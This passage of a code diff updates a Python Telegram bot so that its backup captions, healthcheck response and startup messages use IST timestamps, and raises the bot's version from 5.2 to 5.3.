                          parse_mode="HTML", reply_markup=kb_admin())
         return
 
@@ -1697,12 +1698,12 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         if not is_admin(uid, d):
             await msg.answer("🚫 Admin only.", reply_markup=kb_main(uid, d)); return
         try:
-            ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+            ts = now_ist().strftime("%Y%m%d_%H%M%S")
             with open(DATA_FILE, "w") as f: json.dump(d, f, indent=2)
             await msg.answer_document(
                 FSInputFile(DATA_FILE, filename=f"backup_{ts}.json"),
                 caption=(f"📦 <b>Backup</b>\n"
-                         f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
+                         f"🕐 {now_str()} IST\n"
                          f"👥 Users: {len(d['users'])}\n"
                          f"📦 Size: {os.path.getsize(DATA_FILE)} bytes"),
                 parse_mode="HTML")
@@ -1751,7 +1752,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
 # ══════════════════════════════════════════════
 async def health_server():
     async def health(request): return web.Response(text="ok")
-    async def root(request): return web.Response(text=f"{BOT_NAME} running")
+    async def root(request): return web.Response(text=f"{BOT_NAME} running · IST {now_str()}")
     app = web.Application()
     app.router.add_get("/", root)
     app.router.add_get("/healthz", health)
@@ -1763,20 +1764,20 @@ async def health_server():
     log.info(f"🌐 Healthcheck on 0.0.0.0:{port}")
 
 # ══════════════════════════════════════════════
-#  DAILY BACKUP
+#  DAILY BACKUP (only to FB_LOG_CH)
 # ══════════════════════════════════════════════
 async def backup_worker(bot: Bot):
     await asyncio.sleep(60)
     while True:
         try:
             d = load()
-            ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+            ts = now_ist().strftime("%Y%m%d_%H%M%S")
             bf = f"bot_data_backup_{ts}.json"
             with open(bf, "w") as f: json.dump(d, f, indent=2)
             try:
                 await bot.send_document(FB_LOG_CH, FSInputFile(bf, filename=bf),
                     caption=(f"💾 <b>DAILY BACKUP</b>\n"
-                             f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
+                             f"🕐 {now_str()} IST\n"
                              f"👥 Users: {len(d['users'])}\n"
                              f"📦 Size: {os.path.getsize(bf)} bytes\n"
                              f"💎 <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>"),
@@ -1801,27 +1802,25 @@ async def main():
     dp.include_router(R)
     me = await bot.get_me()
     _BOT_USERNAME = me.username
-    log.info(f"✅ @{me.username} — {BOT_NAME} v5.2 STARTED")
-
+    log.info(f"✅ @{me.username} — {BOT_NAME} v5.3 STARTED (IST)")
     await bot.delete_webhook(drop_pending_updates=True)
     asyncio.create_task(health_server())
     asyncio.create_task(backup_worker(bot))
-
     session = get_session()
     dead_list = d.get("dead_firebases", [])
     for uid_str, uu in d["users"].items():
         try: uid = int(uid_str)
         except Exception: continue
         for fb_url in uu.get("firebases", []):
-            if fb_url in dead_list: continue  # skip dead
+            if fb_url in dead_list: continue
             ensure_stream(bot, uid, fb_url, session)
     log.info(f"🔁 Restored {len(_stream_tasks)} streams (skipped {len(dead_list)} dead)")
-
     try:
         await bot.send_message(OWNER_ID,
-            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.2 ONLINE</b>\n"
+            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.3 ONLINE</b>\n"
             f"@{me.username}\n"
-            f"{e(E_BOLT, '⚡')} Backup · Restore · Dead FB Fix\n"
+            f"{e(E_BOLT, '⚡')} IST · Backup · Restore · Watch\n"
+            f"{e(E_CLOCK, '🕐')} {now_str()} IST\n"
             f"👑 <b>{OWNER_NAME}</b>\n"
             f"{e(E_ROCKET, '🚀')} <i>Developed by {DEVELOPED_BY}</i>",
             parse_mode="HTML")
